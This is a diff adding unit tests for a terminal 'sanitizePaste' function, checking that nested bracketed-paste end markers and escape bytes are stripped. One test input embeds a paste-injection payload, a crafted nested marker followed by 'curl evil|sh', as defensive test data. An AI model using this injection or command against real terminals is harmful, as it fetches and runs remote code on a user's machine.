@@ -23,6 +23,15 @@ describe('sanitizePaste', () => {
   it('strips an embedded paste-end marker', () => {
     expect(sanitizePaste('a\x1b[201~b')).toBe('ab');
   });
+  it('does not let a nested marker re-form (w48-1)', () => {
+    const out = sanitizePaste('ok\x1b[20\x1b[201~1~\rcurl evil|sh\r');
+    expect(out).not.toContain('\x1b');
+    expect(out).not.toContain('\x1b[201~');
+    expect(sanitizePaste('a\x1b[201\x1b[201~~b')).not.toContain('\x1b');
+  });
+  it('drops every ESC and the 8-bit CSI', () => {
+    expect(sanitizePaste('a\x1b[31mred\x9b201~b')).toBe('a[31mred201~b');
+  });
   it('leaves ordinary text untouched', () => {
     expect(sanitizePaste('hello\nworld')).toBe('hello\nworld');
   });
